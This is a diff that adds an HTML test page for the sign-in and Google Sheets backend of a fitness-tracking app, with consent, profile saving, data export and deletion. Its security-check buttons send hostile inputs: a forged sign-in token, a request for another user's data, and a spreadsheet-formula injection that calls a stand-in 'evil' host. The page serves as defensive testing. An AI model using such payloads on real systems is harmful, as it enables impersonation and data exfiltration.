@@ -1,0 +1,239 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MacroMate · Sign-in test</title>
+<meta name="referrer" content="no-referrer">
+<script src="https://accounts.google.com/gsi/client" async defer></script>
+<style>
+  :root{--ink:#1d1d1b;--muted:#6b6b66;--line:#e4e2dc;--bg:#faf9f6;--card:#fff;--red:#d9342b;--ok:#1f7a4d;--bad:#b3261e}
+  *{box-sizing:border-box}
+  body{margin:0;font:15px/1.5 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;background:var(--bg);color:var(--ink)}
+  main{max-width:640px;margin:0 auto;padding:32px 20px 60px}
+  h1{font-size:24px;margin:0 0 4px}
+  h2{font-size:16px;margin:0 0 12px}
+  .sub{color:var(--muted);margin:0 0 24px}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:20px;margin-bottom:16px}
+  [hidden]{display:none!important}
+  label{display:block;font-size:13px;color:var(--muted);margin-bottom:4px}
+  input,select{width:100%;padding:9px 10px;border:1px solid var(--line);border-radius:8px;font:inherit;background:#fff}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+  button{font:inherit;padding:9px 14px;border-radius:8px;border:1px solid var(--line);background:#fff;cursor:pointer}
+  button.primary{background:var(--red);border-color:var(--red);color:#fff}
+  button.danger{color:var(--bad);border-color:#f0c9c6}
+  button:disabled{opacity:.5;cursor:default}
+  .row{display:flex;gap:8px;flex-wrap:wrap;margin-top:14px}
+  .check{display:flex;gap:10px;align-items:flex-start;margin:12px 0}
+  .check input{width:auto;margin-top:4px}
+  .who{display:flex;justify-content:space-between;align-items:center;gap:12px}
+  .pill{font-size:12px;padding:2px 8px;border-radius:99px;background:#eef6f1;color:var(--ok)}
+  #log{font:12px/1.5 ui-monospace,Menlo,Consolas,monospace;white-space:pre-wrap;background:#f4f3ef;border-radius:8px;padding:12px;max-height:260px;overflow:auto;margin:0}
+  .res{margin:6px 0 0;font-size:14px}
+  .pass{color:var(--ok)} .failr{color:var(--bad)}
+  .note{font-size:13px;color:var(--muted)}
+</style>
+</head>
+<body>
+<main>
+  <h1>MacroMate sign-in test</h1>
+  <p class="sub">A test page for the login and database security. It is not the real app.</p>
+
+  <section class="card" id="signin">
+    <h2>1. Sign in</h2>
+    <div id="gbtn"></div>
+    <p class="note" id="setupNote" hidden>The guard's web address isn't set yet. Paste it into <code>GUARD_URL</code> in this file.</p>
+  </section>
+
+  <section class="card" id="me" hidden>
+    <div class="who">
+      <div><strong id="meName"></strong><br><span class="note" id="meEmail"></span></div>
+      <span class="pill" id="meStatus">Signed in</span>
+    </div>
+    <div class="row"><button id="signOut">Sign out</button></div>
+  </section>
+
+  <section class="card" id="consent" hidden>
+    <h2>2. Health data consent</h2>
+    <p>MacroMate stores your body measurements, weight and food logs. These count as health information under the Data Privacy Act (RA 10173). Only you can see your data in the app. The MacroMate team (3 admins) can see the database to run it. You can download or delete everything at any time.</p>
+    <label class="check"><input type="checkbox" id="agree"> <span>I agree that MacroMate may store my health data as described.</span></label>
+    <button class="primary" id="giveConsent" disabled>Continue</button>
+  </section>
+
+  <section class="card" id="profile" hidden>
+    <h2>3. Your profile (saved in the Sheet)</h2>
+    <div class="grid">
+      <div><label for="sex">Sex</label><select id="sex"><option value="M">Male</option><option value="F">Female</option></select></div>
+      <div><label for="birthYear">Birth year</label><input id="birthYear" type="number" inputmode="numeric" placeholder="1998"></div>
+      <div><label for="heightCm">Height (cm)</label><input id="heightCm" type="number" inputmode="decimal" placeholder="170"></div>
+      <div><label for="activity">Activity</label><select id="activity">
+        <option value="1.2">Mostly sitting</option><option value="1.375">Light (1–3 days)</option>
+        <option value="1.55" selected>Moderate (3–5 days)</option><option value="1.725">Hard (6–7 days)</option>
+        <option value="1.9">Very hard</option></select></div>
+      <div><label for="bodyFat">Body fat % (optional)</label><input id="bodyFat" type="number" inputmode="decimal"></div>
+      <div><label for="plan">Plan</label><select id="plan">
+        <option value="">Not set</option><option value="maintain">Maintain</option><option value="cut">Cut</option>
+        <option value="leanbulk">Lean bulk</option><option value="bulk">Bulk</option></select></div>
+    </div>
+    <div class="row">
+      <button class="primary" id="save">Save profile</button>
+      <button id="export">Download my data</button>
+      <button class="danger" id="del">Delete my data</button>
+    </div>
+    <p class="res" id="saveRes"></p>
+  </section>
+
+  <section class="card" id="tests" hidden>
+    <h2>4. Security checks</h2>
+    <p class="note">Each button tries something the guard must refuse.</p>
+    <div class="row">
+      <button id="tFake">Fake sign-in</button>
+      <button id="tOther">Ask for someone else's data</button>
+      <button id="tBad">Save impossible values</button>
+      <button id="tFormula">Save a formula</button>
+    </div>
+    <p class="res" id="testRes"></p>
+  </section>
+
+  <section class="card">
+    <h2>What the guard answered</h2>
+    <pre id="log">Nothing yet.</pre>
+  </section>
+</main>
+
+<script>
+// ---- settings ----------------------------------------------------------
+const CLIENT_ID = "354149294367-fop6i0i9lc8qkt9vtbtd775rp61babqh.apps.googleusercontent.com";
+const GUARD_URL = "https://script.google.com/macros/s/AKfycbxf_uAhDH5SAge22-EnTBpoX4-7UptbfehhnEcQ3xBkPO5ZwWaW5cdmAD6DGrpjG522DA/exec"; // the Apps Script web app address, ending in /exec
+
+// The sign-in token is kept in memory only, never saved in the browser.
+let token = null;
+const $ = id => document.getElementById(id);
+
+function show(id, on){ $(id).hidden = !on; }
+function logLine(label, obj){
+  const box = $("log");
+  if (box.textContent === "Nothing yet.") box.textContent = "";
+  const safe = JSON.stringify(obj, null, 2);
+  box.textContent = `${new Date().toLocaleTimeString()}  ${label}\n${safe}\n\n` + box.textContent;
+}
+
+async function call(action, data, overrideToken){
+  if (!GUARD_URL.startsWith("https://script.google.com/")) {
+    show("setupNote", true);
+    return { ok:false, error:"guard_not_set" };
+  }
+  try {
+    // text/plain keeps this a "simple" request, so the browser doesn't block it.
+    const res = await fetch(GUARD_URL, {
+      method: "POST",
+      headers: { "Content-Type": "text/plain;charset=utf-8" },
+      body: JSON.stringify({ action, data, token: overrideToken ?? token })
+    });
+    const out = await res.json();
+    logLine(action, out);
+    return out;
+  } catch (e) {
+    const out = { ok:false, error:"network", detail:String(e) };
+    logLine(action, out);
+    return out;
+  }
+}
+
+// ---- sign in ------------------------------------------------------------
+async function onSignedIn(resp){
+  token = resp.credential;
+  show("signin", false);
+  const r = await call("hello");
+  if (!r.ok) { $("meStatus").textContent = "Refused: " + r.error; show("me", true); return; }
+  $("meName").textContent = r.name || r.profile?.name || "Signed in";
+  $("meEmail").textContent = r.email || r.profile?.email || "";
+  show("me", true);
+  if (r.needsConsent) { show("consent", true); return; }
+  fillProfile(r.profile);
+}
+
+function fillProfile(p){
+  show("consent", false); show("profile", true); show("tests", true);
+  if (!p) return;
+  for (const k of ["sex","birthYear","heightCm","activity","bodyFat","plan"]) {
+    if (p[k] !== undefined && p[k] !== "") $(k).value = String(p[k]);
+  }
+}
+
+$("agree").addEventListener("change", e => $("giveConsent").disabled = !e.target.checked);
+$("giveConsent").addEventListener("click", async () => {
+  const r = await call("consent");
+  if (r.ok) fillProfile(r.profile);
+});
+
+function formData(){
+  return {
+    sex: $("sex").value, birthYear: $("birthYear").value, heightCm: $("heightCm").value,
+    activity: Number($("activity").value), bodyFat: $("bodyFat").value,
+    weightUnit: "kg", heightUnit: "cm", plan: $("plan").value
+  };
+}
+$("save").addEventListener("click", async () => {
+  const r = await call("saveProfile", formData());
+  $("saveRes").textContent = r.ok ? "Saved." : (r.error === "invalid" ? "Please check: " + r.fields.join(", ") : "Not saved: " + r.error);
+});
+$("export").addEventListener("click", async () => {
+  const r = await call("exportMyData");
+  if (!r.ok) return;
+  const blob = new Blob([JSON.stringify(r.data, null, 2)], { type: "application/json" });
+  const a = Object.assign(document.createElement("a"), { href: URL.createObjectURL(blob), download: "macromate-my-data.json" });
+  a.click(); URL.revokeObjectURL(a.href);
+});
+$("del").addEventListener("click", async () => {
+  if (!confirm("Delete your MacroMate account and all its data? This can't be undone.")) return;
+  const r = await call("deleteMyData");
+  if (r.ok) { show("profile", false); show("tests", false); show("consent", true); $("agree").checked = false; $("giveConsent").disabled = true; }
+});
+$("signOut").addEventListener("click", () => {
+  token = null;
+  if (window.google?.accounts?.id) google.accounts.id.disableAutoSelect();
+  ["me","consent","profile","tests"].forEach(id => show(id, false));
+  show("signin", true);
+});
+
+// ---- security checks ------------------------------------------------------
+function verdict(passed, text){
+  const p = document.createElement("div");
+  p.className = passed ? "pass" : "failr";
+  p.textContent = (passed ? "✓ Blocked: " : "✗ NOT blocked: ") + text;
+  $("testRes").prepend(p);
+}
+$("tFake").addEventListener("click", async () => {
+  const fake = "eyJhbGciOiJSUzI1NiJ9." + btoa(JSON.stringify({ sub:"123", email:"attacker@example.com", aud: CLIENT_ID })).replace(/=+$/,"") + "." + "x".repeat(120);
+  const r = await call("getProfile", null, fake);
+  verdict(!r.ok && r.error === "not_signed_in", "a made-up sign-in token");
+});
+$("tOther").addEventListener("click", async () => {
+  // Tries to name another user. The guard ignores this and uses the sign-in only.
+  const r = await call("getProfile", { userId: "u_someone_else", email: "claire@stakra.co" });
+  const mine = $("meEmail").textContent;
+  verdict(r.ok && r.profile && r.profile.email === mine, "naming another user (you only got your own profile)");
+});
+$("tBad").addEventListener("click", async () => {
+  const r = await call("saveProfile", { ...formData(), heightCm: 900, birthYear: 1500, activity: 7 });
+  verdict(!r.ok && r.error === "invalid", "height 900 cm, birth year 1500, activity 7");
+});
+$("tFormula").addEventListener("click", async () => {
+  const r = await call("saveProfile", { ...formData(), plan: "=IMPORTXML(\"http://evil\",\"//a\")" });
+  verdict(!r.ok, "a spreadsheet formula instead of a plan");
+});
+
+// ---- start --------------------------------------------------------------
+window.addEventListener("load", () => {
+  if (!GUARD_URL.startsWith("https://script.google.com/")) show("setupNote", true);
+  const start = () => {
+    google.accounts.id.initialize({ client_id: CLIENT_ID, callback: onSignedIn, auto_select: false, cancel_on_tap_outside: true });
+    google.accounts.id.renderButton($("gbtn"), { theme: "outline", size: "large", text: "signin_with", shape: "pill" });
+  };
+  if (window.google?.accounts?.id) start();
+  else { const t = setInterval(() => { if (window.google?.accounts?.id) { clearInterval(t); start(); } }, 100); }
+});
+</script>
+</body>
+</html>
